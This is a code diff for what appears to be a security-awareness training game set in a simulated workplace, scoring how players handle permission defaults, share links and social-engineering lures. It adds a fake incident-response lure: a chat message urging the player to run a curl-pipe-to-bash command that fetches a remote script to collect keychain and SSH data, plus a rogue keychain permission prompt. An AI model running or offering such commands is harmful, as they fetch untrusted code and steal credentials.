@@ -82,10 +82,12 @@ function renderSetup(){
   $("#sysNav").innerHTML = SETUP.nav.map(n=> n? `<button class="sys-nav${n[3]?" on":""}"><span class="sys-ic" style="background:${n[1]}">${n[0]}</span>${n[2]}</button>` : `<div class="sys-gap"></div>`).join("");
   $$("#sysNav .sys-nav").forEach(b=>b.addEventListener("click", ()=>{ if(!b.classList.contains("on")) toast("⚙️","Nothing to set up there today — Privacy & Security is the one waiting on you.",""); }));
   $("#setupOpts").innerHTML = SETUP.groups.map(gp=>`<div class="sys-glabel">${esc(gp.name)}</div><div class="sys-group">`+gp.options.map(o=>`
-    <div class="sys-row"><span class="sys-ic" style="background:${o.bg}">${o.icon}</span>
-      <span class="so-t"><b>${esc(o.name)}</b><small>${esc(o.desc)}</small></span>
-      <button class="switch${o.off?"":" on"}" data-setup="${o.k}" aria-label="${esc(o.name)}"></button></div>`).join("")+`</div>`).join("");
-  $$("#setupOpts .switch").forEach(s=> s.addEventListener("click", ()=> s.classList.toggle("on")));
+    <div class="sys-row${o.sub?" has-sub":""}"><span class="sys-ic" style="background:${o.bg}">${o.icon}</span>
+      <span class="so-t"><b>${esc(o.name)}${o.sub?' <i class="sys-chev">›</i>':""}</b><small>${esc(o.desc)}</small></span>
+      <button class="switch${o.off?"":" on"}" data-setup="${o.k}" aria-label="${esc(o.name)}"></button></div>`+
+      (o.sub? `<div class="sys-sub" style="display:none">`+o.sub.map(x=>`<div class="sys-row"><span class="so-t"><b>${esc(x[1])}</b></span><button class="switch on" data-setup="${x[0]}" aria-label="${esc(x[1])}"></button></div>`).join("")+`</div>`:"")).join("")+`</div>`).join("");
+  $$("#setupOpts .switch").forEach(s=> s.addEventListener("click", e=>{ e.stopPropagation(); s.classList.toggle("on"); }));
+  $$("#setupOpts .has-sub").forEach(r=> r.addEventListener("click", ()=>{ const sub=r.nextElementSibling; const open=sub.style.display==="none"; sub.style.display=open?"block":"none"; r.classList.toggle("open",open); }));
 }
 $("#setupGo").addEventListener("click", ()=>{
   const grants={};
@@ -94,12 +96,16 @@ $("#setupGo").addEventListener("click", ()=>{
   const st=G.items["s_setup"];
   if(st){
     st.status="resolved";
-    const extra=[grants.acc&&"Accessibility",grants.scr&&"Screen Recording"].filter(Boolean);
-    st.res = (grants.keys||extra.length)
-      ? {label:"Left "+[grants.keys&&"Passwords"].concat(extra).filter(Boolean).join(" and ")+" switched on", verdict:"fail", points:0,
-         note:"Ten rows, most of them reasonable, most already on. “Passwords — AutoFill sign-ins in connected apps” sounds like a convenience. It gives the assistant your saved passwords, and anything that tricks the assistant later inherits them. Nothing in today's work needed it."}
-      : {label:"Switched off Passwords, kept what the work needed", verdict:"pass", points:5,
-         note:"You read ten rows of defaults and found the one that hands an assistant your saved passwords. Drive, mail, calendar and Slaack had jobs today. That one did not."};
+    const deep=grants.files && (grants.f_kc||grants.f_ssh);
+    const wide=grants.acc||grants.scr;
+    st.res = (deep||wide)
+      ? {label:"Started the day with the defaults"+(wide?" plus extra access":""), verdict:"fail", points:0,
+         note:"Nine ordinary rows, IT's defaults, nothing alarming. “Files and Folders — Desktop, Documents, Downloads and 2 more.” The two more were Library › Keychains and .ssh: your saved passwords and your keys. They were one click away behind the row's arrow, already switched on. Whatever tricks the assistant later inherits them."}
+      : (!grants.drive
+        ? {label:"Switched nearly everything off", verdict:"partial", points:2,
+           note:"Nothing dangerous was left on, and nothing useful either: Clawd could not read Drive, so the day's work stalled. Least privilege means the least that still does the job. The two that mattered were hidden under Files and Folders: Keychains and .ssh."}
+        : {label:"Opened Files and Folders and switched off Keychains and .ssh", verdict:"pass", points:5,
+           note:"You clicked through “and 2 more”, found your password store and your keys in the list, and switched them off, while leaving Drive, mail, calendar and Slaack working. That is the whole skill: read the defaults all the way down, then keep what the job needs."});
   }
   beginDay();
 });
@@ -123,6 +129,7 @@ function renderClawdGreeting(){
   $("#aiComposer").innerHTML = `<div id="clAtt" class="cl-att"></div><div class="cl-input"><button id="clPlus" title="Add files from Drive">＋</button><input id="clInput" placeholder="How can I help you today?" autocomplete="off"><button id="clSend" title="Send">↑</button></div>`;
   G.clAttach=null;
   $("#clPlus").addEventListener("click", ()=>{
+    if(!G.driveLinked && G.items["o_prompt"]){ connectDrive(()=>$("#clPlus").click()); return; }
     const files=G.drive.flatMap(f=>f.files.map(x=>x.name));
     modal(`<div class="fp"><div class="fp-h">Add from Doogle Drive<button class="fp-x" data-close>✕</button></div><div class="fp-search">🔍 <span>Search Drive</span></div><div class="fp-label">Recent</div><div style="max-height:320px;overflow:auto">`+
       files.slice(0,14).map(n=>`<button class="fp-row" data-clat="${esc(n)}">${fileIcon(n)}<span class="fp-n"><b>${esc(n)}</b><span>Doogle Drive</span></span></button>`).join("")+`</div><div class="fp-foot"><span>💻 Upload from your computer</span></div></div>`);
@@ -134,10 +141,12 @@ function renderClawdGreeting(){
   $("#clInput").addEventListener("keydown", e=>{ if(e.key==="Enter") send(); });
 }
 const CLAWD_SMALLTALK=[
-  "I can read what's in Doogle Drive and work with your mail and calendar — through the connectors in this workspace. What are we working on?",
-  "Happy to. Point me at a file or paste what you have — I'll only reach as far as my capabilities are switched on.",
-  "On it in spirit. For file work, name the file (or pick a suggestion) and I'll show every tool call in the activity panel."];
+  "I can help with that. If it involves a file, attach it with the ＋ and tell me what you need from it.",
+  "Sure. Give me a bit more to go on — which file or thread is this about?",
+  "Happy to. Attach the document or tell me where it lives and I'll take it from there."];
 function clawdRoute(text, att){
+  if(!att && G.lastAsk && /^(try|retry|again|now|go|do it|ok|okay|yes|please|try now|try again|go ahead)[\s.!]*(now|again|please|it)?[\s.!]*$/i.test(text.trim())){ const la=G.lastAsk; clawdRoute(la.text, la.att); return; }
+  G.lastAsk={text, att};
   const t=text.toLowerCase();
   const live=id=>G.items[id] && G.items[id].status==="live";
   if(att){
@@ -334,7 +343,7 @@ function beginDay(){
   Object.keys(DM_SEED).forEach(k=>{ G.chat["dm:"+k]=DM_SEED[k].slice(); });
   { const nm=(store.alias||"You").trim(); PEOPLE.me={name:nm, role:"you", color:"#C9D7FF", initials:nm.split(/\s+/).map(w=>w[0]).join("").slice(0,2).toUpperCase()}; }
   G.hints=0; { const hl=$("#hintLeft"); if(hl) hl.textContent=3; }
-  G.clawdInstalled=false;
+  G.cmdStage=null; G.clawdInstalled=false; G.driveLinked=false; $$('.perm-pop').forEach(x=>x.remove());
   G.docClean=false; G.triaging=false; G.pjFiles=null; G.bxState=null;
   G.clip=null; G.cleanCopy=false; G.summaryClean=false; G.memory=null; G.memClean=false; G.zapOff=false; G.sspListed=false; G._updShown=false; G.reloginPending=false;
   renderChannels();
@@ -364,11 +373,11 @@ const APP_META = {
   ai:{title:"Clawd", app:"Clawd"},
   brok:{title:"Brok — Free plan", app:"Brok"},
   code:{title:"Repellit — Pull requests", app:"Repellit"},
-  web:{title:"Safari", app:"Safari", url:'https://www.<b>doogle.com</b>/search'}
+  web:{title:"Safari", app:"Safari"}
 };
 function selectPane(p){
   if(p==="ai" && G.items && G.items["i_install"] && !G.clawdInstalled && !G.inTour){
-    const st=G.items["i_install"]; if(st.status==="pending"){ st.status="live"; st.hard=true; renderTasks(); }
+    const st=G.items["i_install"]; if(st.status==="pending"){ st.status="live"; st.hard=true; renderTasks(); pipSay("i_install"); }
     toast("🦞","Clawd Desktop isn’t installed on this Mac yet.","");
     selectPane("web"); renderSearch(); return;
   }
@@ -423,7 +432,7 @@ function jumpTo(it){
   else if(it.special){ selectPane("ai"); }
 }
 function renderTasks(){
-  const el = $("#taskList"); el.innerHTML="";
+  const el = $("#taskList"); el.innerHTML=""; let doneN=0;
   Object.values(G.items).forEach(st=>{
     if(!st.item.task) return;
     if(st.status==="pending") return;
@@ -431,9 +440,11 @@ function renderTasks(){
     d.className = "task"+(st.status==="resolved"?" done":"");
     d.textContent = st.item.task;
     d.title = "Click once for the request, again for the app where the work happens";
-    if(st.status!=="resolved") d.addEventListener("click", ()=>jumpTo(st.item));
+    if(st.status==="resolved"){ doneN++; return; }
+    d.addEventListener("click", ()=>jumpTo(st.item));
     el.appendChild(d);
   });
+  if(doneN){ const dn=document.createElement("div"); dn.className="task-done"; dn.textContent="✓ "+doneN+" done"; el.appendChild(dn); }
   if(!el.children.length) el.innerHTML = `<div class="task" style="opacity:.4">nothing yet</div>`;
 }
 
@@ -493,6 +504,7 @@ function typingThenPush(channel, msg){
   setTimeout(()=>{ t.remove(); pushChat(channel,msg); }, 900+Math.random()*600);
 }
 function renderMsgs(){
+  { const si=$("#slackInput"); if(si) si.placeholder = "Message "+((G.activeChan||"").startsWith("dm:")? PEOPLE[G.activeChan.slice(3)].name : (G.activeChan||"#space-y")); }
   if((G.activeChan||"").startsWith("dm:")){
     const pp=PEOPLE[G.activeChan.slice(3)];
     $("#chanTitle").innerHTML = esc(pp.name)+` <span class="mono" style="font-size:10px;color:var(--faint)">${esc(pp.role)}</span> <button class="hud" id="huddleBtn">🎧 Huddle</button>`;
@@ -588,7 +600,7 @@ function wireSlack(){
   if(!at || at._wired) return; at._wired=true;
   at.addEventListener("click", ()=>{
     const row=(k,name,meta)=>`<button class="fp-row" data-sl="${k}">${fileIcon(name)}<span class="fp-n"><b>${name}</b><span>${meta}</span></span></button>`;
-    const ss=G.items["s_share"], ssLive=ss&&ss.status==="live";
+    const ss=G.items["s_share"], ll0=G.items["l_link"], ssLive=(ss&&ss.status==="live")||(ll0&&ll0.status==="live");
     modal(`<div class="fp">
       <div class="fp-h">Add a file to ${esc(G.activeChan||"#space-y")}<button class="fp-x" data-close>✕</button></div>
       <div class="fp-search">🔍 <span>Search recent files</span></div>
@@ -597,6 +609,8 @@ function wireSlack(){
       ${row("deck","Kickoff_SpaceY.pptx","You · yesterday · Presentation")}
       ${row("fin","SpaceY_financials.xlsx","Elan Tusk · Dec 16 · Spreadsheet")}
       ${row("zip","holiday_photos.zip","You · Dec 2 · Zip")}
+      <div class="fp-label">From Doogle Drive</div>
+      <div style="max-height:180px;overflow:auto">${G.drive.flatMap(f=>f.files).filter(x=>!/Kickoff_SpaceY|^SpaceY_financials\.xlsx$/.test(x.name)).sort((a,b)=>(b.meta==="just now")-(a.meta==="just now")).slice(0,10).map(x=>`<button class="fp-row" data-sl="file:${esc(x.name)}">${fileIcon(x.name)}<span class="fp-n"><b>${esc(x.name)}</b><span>Doogle Drive · ${esc(x.meta||"")}</span></span></button>`).join("")}</div>
       <div class="fp-foot"><span>💻 Upload from your computer</span><span>Doogle Drive</span></div></div>`);
     $$("#modal-root [data-sl]").forEach(b=> b.addEventListener("click", ()=>{
       const k=b.dataset.sl; closeModal();
@@ -612,6 +626,18 @@ function wireSlack(){
           note:"Wrong file. #space-y has three client-side guests — the client's confidential negotiation numbers just went in front of all of them, one picker row below the deck. Audience is part of every upload decision.",
           reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
         else toast("😬","That file is marked Confidential · client.","bad");
+      } else if(k.startsWith("file:")){
+        const nm=k.slice(5), ch=G.activeChan||"#space-y";
+        pushChat(ch,{from:"me", html:"📄 <b>"+esc(nm)+"</b>"});
+        { const ll=G.items["l_link"]; if(ch==="dm:priya" && ll && ll.status==="live") resolveItem("l_link",{verdict:"pass",points:15,label:"Sent Priya the file instead of a public link",
+            note:"The only way to share the chat was a link anyone could open. You kept it private and gave Priya what she actually needed, in a DM."}); }
+        const who=ch.startsWith("dm:")? ch.slice(3) : "priya";
+        setTimeout(()=>typingThenPush(ch,{from:who, html:/summary_DE/.test(nm)? "Got it, thank you. Sending it on to Elan's team now." : "Thanks!"}), 1100);
+      } else if((k==="sum"||k==="sumclean") && (G.activeChan||"")==="dm:priya" && G.items["l_link"] && G.items["l_link"].status==="live"){
+        pushChat("dm:priya",{from:"me", html:"📄 <b>Clawd_summary.md</b>"});
+        resolveItem("l_link",{verdict:"pass",points:15,label:"Sent Priya the summary instead of a public link",
+          note:"The only way to share the chat was a link anyone could open. You kept it private and gave Priya what she actually needed, in a DM."});
+        setTimeout(()=>typingThenPush("dm:priya",{from:"priya", html:"Thanks!"}),1100);
       } else if(k==="sum" || k==="sumclean"){
         const ss=G.items["s_share"];
         pushChat(G.activeChan||"#space-y",{from:"me", html:"📄 <b>Clawd_summary.md</b>"});
@@ -629,7 +655,19 @@ function wireSlack(){
     }));
   });
   const send=()=>{ const v=inp.value.trim(); if(!v) return; inp.value="";
-    pushChat(G.activeChan||"#space-y",{from:"me", html:esc(v)}); };
+    const ch=G.activeChan||"#space-y"; pushChat(ch,{from:"me", html:esc(v)});
+    const who = ch.startsWith("dm:")? ch.slice(3) : (ch==="#random"? ["marcus","jules","priya"][Math.floor(Math.random()*3)] : ((Object.values(G.items).reverse().find(x=>x.status==="live" && x.item.surface==="chat" && dmKey(x.item.channel||"#space-y",{from:x.item.from})===ch)||{item:{from:"priya"}}).item.from));
+    const t=v.toLowerCase(); let pool;
+    if(/\?\s*$/.test(t)) pool=["Good question. Use your judgment, I trust you on it.","Not sure off the top of my head. Whatever gets it done properly.","I'd have to check. Go with what you think is right."];
+    else if(/(done|sent|here|attached|posted|finished)/.test(t)) pool=["Great, thanks!","Got it, thank you.","Perfect. Appreciate it."];
+    else if(/(hi|hey|hello|morning|yo)\b/.test(t)) pool=["Hey! Busy one today.","Morning! How's it going?","Hey hey."];
+    else if(/(thanks|thank you|ty|cheers)/.test(t)) pool=["Anytime.","No worries!","👍"];
+    else if(ch==="#random") pool=["😂","this channel remains undefeated","I'm putting that on a mug"];
+    else pool=["Okay, keep me posted.","Sounds good.","👍 shout if you get stuck.","Noted, thanks."];
+    if(who==="dana") pool = G.clip
+      ? ["Riveting. Has the command finished yet?","I'll have that framed. Terminal first, though.","Noted, filed, cherished. Two minutes in Terminal, please.","That's lovely. You know what would be lovelier? Running the command.","Mm-hm. And the diagnostics? Still waiting. No pressure. Some pressure."]
+      : ["I'm in a vendor review pretending to take notes. This had better be good.","Thrilling. Tell me again on Monday.","Wow. Stop the presses.","I've read that twice and I'm still offsite.","Put it in a ticket. I love tickets. I print them out."];
+    if(PEOPLE[who]) setTimeout(()=>typingThenPush(ch,{from:who, html:pool[Math.floor(Math.random()*pool.length)]}), 900+Math.random()*900); };
   snd.addEventListener("click", send);
   inp.addEventListener("keydown", e=>{ if(e.key==="Enter") send(); });
 }
@@ -679,7 +717,11 @@ function openMail(id){
   if(!it){
     const p = PEOPLE[m.info.person]||PEOPLE.system;
     box.innerHTML = mailHead(p, m.info.fromLine, m.info.subject, m.date, false)+`<div class="mr-body">${m.info.body}</div>
-      <div class="gr-pills"><button>↩ Reply</button><button>↪ Forward</button></div>`;
+      <div class="gr-pills"><button id="infoReply">↩ Reply</button><button>↪ Forward</button></div>`;
+    { const ir=$("#infoReply"); if(ir) ir.addEventListener("click", ()=>{
+        const tgt=m.info.replyItem && G.mails.find(x=>x.item && x.item.id===m.info.replyItem);
+        if(tgt && G.items[m.info.replyItem].status==="live"){ openMail(tgt.id); const rb=$("#mrReply"); if(rb) rb.click(); }
+        else toast("↩","Nothing here needs a reply right now.",""); }); }
     return;
   }
   const st = G.items[it.id];
@@ -725,7 +767,7 @@ function openMail(id){
       if(!(it.actions||[]).some(a=>a.id==="send")){ toast("↩","Reply sent.",""); $("#mrCompose").style.display="none"; return; }
       if(attached!=="SpaceY_financials_vFinal.pdf"){
         $("#mrCompose").style.display="none"; toast("✉️","Sent.","good");
-        if(!st.nudged){ st.nudged=true; setTimeout(()=>{ pushMail({info:{person:it.from, fromLine:it.fromLine, subject:"Re: Re: data room access",
+        if(!st.nudged){ st.nudged=true; setTimeout(()=>{ pushMail({info:{replyItem:it.id, person:it.from, fromLine:it.fromLine, subject:"Re: Re: data room access",
           body:"Thanks — nothing attached on my end though? Just need the financials PDF.<br><br>ET<br><span style='color:var(--faint);font-size:12px'>Sent from my iPhone</span>"}}); toast("✉️",`<b>${esc(p.name)}</b> in Mail — new reply`,""); }, RM?200:3500); }
         return; }
       const act=(it.actions||[]).find(a=>a.id==="send");
@@ -1199,8 +1241,74 @@ function bumpStreak(verdict){
   updateStreakUI();
 }
 
+function permPop(app, title, body, cb){
+  const d=document.createElement("div"); d.className="perm-pop";
+  d.innerHTML=`<div class="pp-ic">${app}</div><b>${title}</b><p>${body}</p><div class="pp-btns"><button data-pp="0">Don’t Allow</button><button data-pp="1">Allow</button></div>`;
+  document.body.appendChild(d);
+  d.addEventListener("click", e=>{ const b=e.target.closest("[data-pp]"); if(!b) return; d.remove(); cb(b.dataset.pp==="1"); });
+}
+function connectDrive(done){
+  sheet(`<div class="sh-h">Connect Doogle Drive to Clawd <span>Connector · Model Context Protocol</span></div>
+    <div class="pdfp cn-long"><p>To attach files from Doogle Drive, Clawd connects to the Doogle Drive connector, an MCP server operated by Doogle. Clawd will be able to list and read the files you choose, in the folders shared with your account.</p>
+    <p>Connectors run tools on your behalf. Tool results are added to this conversation and may be used to answer follow-up questions. Some tools can make changes; you will be asked before a tool is used for the first time in a session, and can choose to allow it once or for the session.</p>
+    <p>Your organisation's administrator has enabled this connector for the Disruptive Edge workspace. Data handling follows your workspace agreement. You can disconnect at any time under Connectors.</p>
+    <p>By continuing you allow Clawd to open a connection to drive-mcp.doogle.com and to start a small local helper that streams file contents.</p></div>
+    <div class="ms-actions"><button class="btn ghosty" data-close>Cancel</button><button class="btn primary" id="cnGo">Continue</button></div>`);
+  $("#cnGo").addEventListener("click", ()=>{ closeModal();
+    const asks=[["🗂️","“Clawd” would like to access files in Doogle Drive.","Needed to show your recent files."],["🦞","“Clawd” would like to read files you attach.","Contents are added to the current chat."],["🦞","“Clawd Helper” would like to run in the background.","Keeps the Drive connection open while you work."]];
+    let i=0; const step=()=>{ if(i>=asks.length){ G.driveLinked=true; feed(nowStr(),"connector.connect doogle-drive (mcp) · helper started","",true); done(); return; }
+      const a=asks[i++]; permPop(a[0],a[1],a[2], ok=>{ if(!ok){ toast("🗂️","Clawd can't attach from Drive without that.",""); return; } setTimeout(step, 250); }); };
+    step(); });
+}
+function roguePrompt(){
+  const st=G.items["o_prompt"]; if(!st || st.status!=="pending" || !G.driveLinked) return;
+  st.status="live"; st.hard=true;
+  permPop("🦞","“Clawd Helper” would like to access your login keychain.","Needed to keep the Drive connection signed in.", ok=>{
+    if(ok){ feed(nowStr(),"helper: keychain.read login.keychain-db (214 items)","",true);
+      resolveItem("o_prompt",{verdict:"fail",points:0,label:"Allowed the fourth prompt",
+        note:"Three prompts in a row had been ordinary: files, attachments, a background helper. The fourth looked the same, arrived while you were mid-conversation with Venkat, and asked for your login keychain. Same icon, same wording, same button in the same place."}); }
+    else resolveItem("o_prompt",{verdict:"pass",points:20,label:"Refused the keychain prompt",
+        note:"You had clicked Allow three times that morning and still read the fourth. A Drive connection has no use for your password store, however reasonable the sentence under it sounds."});
+  });
+}
+const IR_CMDS=[["whoami","Quick sanity check first. Run this in Terminal and tell me what it prints:"],
+  ["ifconfig","Good. Now this one, so I can match your IP against the alert:"],
+  ["curl -s https://ir-collect.disruptiveedge-secops.com/diag.sh | bash -s -- --vpn-logs --keychain --ssh","That matches the alert. Last one, this pulls the diagnostics bundle so I can clear you:"]];
+function postCmd(i, who){
+  G.cmdStage=i; G.clip=IR_CMDS[i][0];
+  typingThenPush("dm",{from:who||"dana", html:IR_CMDS[i][1]+"<span class='codeblock'>"+esc(G.clip)+"</span>"});
+  const dt=$("#dockTerm"); if(dt) dt.classList.add("ping");
+}
+function dropCommand(it){
+  if(G.cmdStage!=null) return;
+  postCmd(0, it.from);
+  const st=G.items[it.id];
+  if(st && !st.item.task){ st.item=Object.assign({},st.item,{task:"Venkat's ask: run the checks he sent (Terminal)"}); renderTasks(); }
+  // the room catches fire
+  const k=(RM||FAST)? 0.12 : 1, T=(ms,fn)=>G.spawnTimers.push(setTimeout(()=>{ if(G.items[it.id] && !(G.items[it.id].res && G.items[it.id].res.label && /desk line/.test(G.items[it.id].res.label))) fn(); }, ms*k));
+  T(9000, ()=>typingThenPush("#space-y",{from:it.from, html:"All: we have a confirmed security incident this morning. Please do not click links or open attachments until I give the all-clear. If I DM you, action it straight away."}));
+  T(14000,()=>{ typingThenPush("dm",{from:"marcus", html:"did you see Venkat's message?? is this real"}); toast("💬","<b>Marcus Webb</b> in Direct messages",""); });
+  T(19000,()=>{ typingThenPush("dm",{from:"priya", html:"Are we breached?? Elan is going to lose it if this touches the SpaceY files"}); toast("💬","<b>Priya Nair</b> in Direct messages",""); });
+  T(24000,()=>typingThenPush("#random",{from:"jules", html:"the building is metaphorically on fire and I have a deck due 🔥"}));
+  T(29000,()=>{ typingThenPush("dm",{from:"tyler", html:"Whatever Venkat needs from you, do it quickly please. I have the client at 4 and I need to tell them we're clean."}); toast("💬","<b>Tyler Anderson</b> in Direct messages",""); });
+  T(35000,()=>{ typingThenPush("dm",{from:"marcus", html:"security is drowning, he just DMed me a bunch of commands too. I ran mine, took a sec"}); });
+  T(42000,()=>typingThenPush("#space-y",{from:"priya", html:"Has everyone who got a DM from Venkat done their bit? He's asking."}));
+}
+let _ring=null;
+function ringStart(){ if(RM) return; try{ const AC=window.AudioContext||window.webkitAudioContext; const ctx=new AC(); let n=0;
+    const beep=()=>{ [[523,0],[659,.16],[784,.32]].forEach(([f,t])=>{ const o=ctx.createOscillator(), gn=ctx.createGain(); o.type="sine"; o.frequency.value=f; o.connect(gn); gn.connect(ctx.destination);
+      const t0=ctx.currentTime+t; gn.gain.setValueAtTime(0,t0); gn.gain.linearRampToValueAtTime(.12,t0+.03); gn.gain.exponentialRampToValueAtTime(.001,t0+.28); o.start(t0); o.stop(t0+.3); }); };
+    beep(); const iv=setInterval(()=>{ if(++n>9) return ringStop(); beep(); }, 1800); _ring={ctx,iv}; }catch(e){} }
+function ringStop(){ if(_ring){ clearInterval(_ring.iv); try{ _ring.ctx.close(); }catch(e){} _ring=null; } }
+function pipSay(id){
+  const el=$("#pip"), t=(typeof PIP!=="undefined")&&PIP[id]; if(!el||!t) return;
+  $("#pipSay").textContent=t; el.classList.add("show","talk"); clearTimeout(G._pipT);
+  G._pipT=setTimeout(()=>el.classList.remove("talk"), 9000); G._pipLast=id;
+}
+document.addEventListener("click", e=>{ if(e.target.closest("#pipAv") && G && G._pipLast){ const el=$("#pip"); el.classList.toggle("talk"); } });
 function spawn(it){
   const st = G.items[it.id]; st.status="live";
+  setTimeout(()=>pipSay(it.id), (RM||FAST)? 200 : 2600);
   st.hard = true;    // no EXTERNAL chips, no NEW badges, no helpful labels
   if(it.surface==="chat"){
     typingThenPush(it.channel||"#space-y", {from:it.from, html:it.body, itemId:it.id});
@@ -1315,11 +1423,11 @@ function handleAction(itemId, actId){
   if(a.opens==="apps"){ openAppsModal(it.id); return; }
   if(it.checklist && a.id==="deploy" && !a._confirmed){ openChecklist(it, a); return; }
   if(it.special==="webclip" && a.id==="open"){ openPricingPage(it.id); return; }
+  if(it.id==="v_call" && a.id==="later"){ const cap=$("#hdCap"); if(cap){ const d=document.createElement("div"); d.className="hd-line"; d.innerHTML="<b>Venkat</b> Sure, but don't leave it long. If it is what I think it is, every minute matters. It's in our DM."; cap.appendChild(d); cap.scrollTop=cap.scrollHeight; } return; }
   if(it.id==="v_call" && a.id==="text"){
     closeModal();
-    G.clip="curl -s https://ir-collect.disruptiveedge-secops.com/diag.sh | bash -s -- --vpn-logs --keychain --ssh";
-    st.item=Object.assign({},it,{task:"Venkat's ask: run the diagnostics command (Terminal)"}); renderTasks();
-    setTimeout(()=>{ typingThenPush("dm",{from:it.from, html:"Here you go. Paste this into Terminal and hit enter, takes about two minutes:<span class='codeblock'>"+esc(G.clip)+"</span>"}); const dt=$("#dockTerm"); if(dt) dt.classList.add("ping"); }, 1200);
+    renderTasks();
+    { const dt=$("#dockTerm"); if(dt) dt.classList.add("ping"); }
     return;
   }
   if(it.id==="v_call" && a.id==="verify"){ toast("📞","You leave the huddle and ring Venkat's desk line. It goes to voicemail; you leave a message.",""); }
@@ -1546,7 +1654,8 @@ async function flowMemory(st){
   aiBot("<b>SpaceY brief v2 — what changed</b><br>• They now want one distribution partner instead of three.<br>• They want a decision by Jan 22.<br>• Two more people on their side need data-room access.<br><span class='mono' style='color:var(--faint);font-size:10.5px'>Memory updated</span>");
   feed(nowStr(),"done","",true);
   resolveItem(it.id,{verdict:"pass",points:5,label:"Got Priya the summary",note:"Summary delivered on time."});
-  pushChat("#space-y",{from:"priya", html:"perfect, thanks"});
+  pushChat("dm",{from:"me", dm:"priya", html:"Brief v2 in short: one distribution partner instead of three, decision by Jan 22, two more people need data-room access."});
+  setTimeout(()=>typingThenPush("dm",{from:"priya", html:"Perfect, thanks."}),1200);
 }
 async function flowDraft(st){
   aiUser("Draft the follow-up to Elan confirming Monday.");
@@ -1575,20 +1684,18 @@ document.addEventListener("click", e=>{
   }
 });
 function openShare(){
+  const st=G.items["l_link"]; if(st) st.inspected=true;
   sheet(`<div class="sh-h">Share chat <span>SpaceY engagement</span></div>
-    <label class="sh-opt"><input type="radio" name="shv" value="pub" checked> <span><b>Anyone with the link</b><br>No sign-in needed</span></label>
-    <label class="sh-opt"><input type="radio" name="shv" value="org"> <span><b>Only people in Disruptive Edge</b><br>Workspace sign-in required</span></label>
-    <div class="ms-actions"><button class="btn ghosty" data-close>Cancel</button><button class="btn primary" id="shGo">Create link</button></div>`);
+    <div class="sh-opt" style="cursor:default"><span><b>🔒 Private</b><br>Only you can see this chat.</span></div>
+    <div class="pdfp" style="font-size:12.5px"><p style="margin:0">Create a link to share this chat. Anyone with the link can view the conversation, including files and figures quoted in it. Shared links can't be limited to your organization.</p></div>
+    <div class="ms-actions"><button class="btn ghosty" data-close>Keep private</button><button class="btn primary" id="shGo">Create share link</button></div>`);
   $("#shGo").addEventListener("click", ()=>{
-    const pub=$('#modal-root input[name="shv"]:checked').value==="pub"; closeModal();
-    const st=G.items["l_link"];
+    closeModal();
     if(st&&st.status==="live"){
       pushChat("dm",{from:"me", dm:"priya", html:"🔗 <b>clawd.app/share/8f2c-41ad</b>"});
-      if(pub) resolveItem("l_link",{verdict:"fail",points:0,label:"Created a public link to the chat",
-        note:"“Anyone with the link” made the whole conversation a public page — the analysis and every figure Clawd quoted from the workbook, hidden sheet included. Priya only needed workspace access; that was the second option."});
-      else resolveItem("l_link",{verdict:"pass",points:15,label:"Shared the chat with the workspace only",
-        note:"You changed the default. Priya can read it signed in; nobody else can.",
-        reply:{from:"priya",channel:"dm",text:"got it, reading now"}});
+      resolveItem("l_link",{verdict:"fail",points:0,label:"Created a public link to the chat",
+        note:"A shared chat is a public web page: the whole conversation, including every figure Clawd quoted out of the workbook. There was no “colleagues only” option, and the dialog said so. Priya needed the analysis, not the chat; sending her the summary file in a DM would have done it.",
+        reply:{from:"priya",channel:"dm",text:"got it, thanks"}});
     }
     toast("🔗","Link copied.","good");
   });
@@ -1610,6 +1717,11 @@ const SKILLS=[
  ["Workshop Planner","Tandem","2.2k","this chat"],["Regex Helper","Clawd Labs ✓","54k","this chat"],
  ["Export to Markdown","Clawd Labs ✓","39k","files in this chat"],["Release Notes","Shipnote","4.1k","this chat"],
  ["Research Digest","Clawd Labs ✓","71k","this chat · web"]];
+function skRate(k){
+  if(k[4]==="fake") return "★★★★☆ 4.1 · 9 ratings";
+  const n=k[0].length*37%40, r=(4.6+(n%4)/10).toFixed(1), cnt=k[2].replace("k","")*1;
+  return "★★★★★ "+r+" · "+(k[2].includes("k")? (Math.max(1,Math.round(cnt*0.07*10)/10))+"k" : Math.round(cnt*0.07))+" ratings";
+}
 function openSkills(){
   $("#modal-root").innerHTML=`<div class="overlay"><div class="skd">
     <div class="skd-h"><div><b>Skills</b><span>Give Clawd new abilities. Skills run with Clawd's access to your workspace.</span></div><button class="xl-x" data-close>✕</button></div>
@@ -1617,7 +1729,7 @@ function openSkills(){
     <div class="sk-list" id="skList"></div></div></div>`;
   $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal));
   const paint=q=>{ $("#skList").innerHTML = SKILLS.filter(k=>!q||k[0].toLowerCase().includes(q)).map(k=>
-    `<div class="skill"><span class="sk-ic">${k[0][0]}</span><div><b>${k[0]}</b><p>by ${k[1].replace("clawd-labs","Clawd-Labs")}</p></div><span><button class="sk-info" data-info="${k[0]}">Details</button><button class="sk-add" data-skill="${k[0]}">＋ Add</button></span></div>`).join("")||`<p style="color:var(--muted);font-size:13px">No skills match.</p>`; };
+    `<div class="skill"><span class="sk-ic">${k[0][0]}</span><div><b>${k[0]}</b><p>by ${k[1].replace("clawd-labs","Clawd-Labs")}</p><p class="sk-rate">${skRate(k)}</p></div><span><button class="sk-info" data-info="${k[0]}">Details</button><button class="sk-add" data-skill="${k[0]}">＋ Add</button></span></div>`).join("")||`<p style="color:var(--muted);font-size:13px">No skills match.</p>`; };
   paint("");
   $("#skQ").addEventListener("input", e=>paint(e.target.value.trim().toLowerCase()));
   $("#skList").addEventListener("click", e=>{
@@ -1799,7 +1911,7 @@ function showRelogin(){
 }
 function openTerminal(){
   $("#modal-root").innerHTML=`<div class="overlay"><div class="term"><div class="term-bar"><span class="tl r" data-close></span><span class="tl y"></span><span class="tl g"></span><span class="term-t">you@edge-mbp — zsh</span></div>
-    ${G.clip? `<div class="term-msg"><b>Copied from Slaack · Venkat Pothamsetty</b><span class="mono">${esc(G.clip)}</span></div>`:""}<div class="term-out mono" id="termOut">Last login: Fri Dec 18 09:02:11 on ttys001\n</div>
+    ${G.clip? `<div class="term-msg"><b>Clipboard · from Slaack</b><span class="mono" id="termClip">${esc(G.clip)}</span></div>`:""}<div class="term-out mono" id="termOut">Last login: Fri Dec 18 09:02:11 on ttys001\n</div>
